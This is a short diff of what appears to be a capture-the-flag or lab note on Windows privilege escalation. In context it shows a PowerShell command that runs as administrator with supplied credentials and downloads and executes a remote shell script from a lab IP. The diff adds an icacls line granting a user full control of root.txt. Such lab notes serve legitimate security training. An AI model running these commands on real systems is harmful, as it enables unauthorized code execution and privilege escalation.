@@ -14,6 +14,11 @@ $creds = New-Object System.Management.Automation.PSCredential('administrator',$p
 Start-Process -FilePath "powershell" -argumentlist "IEX(New-Object Net.webClient).downloadString('http://10.10.16.9/shell2.ps1')" -Credential $creds
 ```
 
+# Chmod +r roo.txt
+```
+icacls root.txt /grant alfred:F
+```
+
 # Links
 https://infosecwriteups.com/privilege-escalation-in-windows-380bee3a2842
 
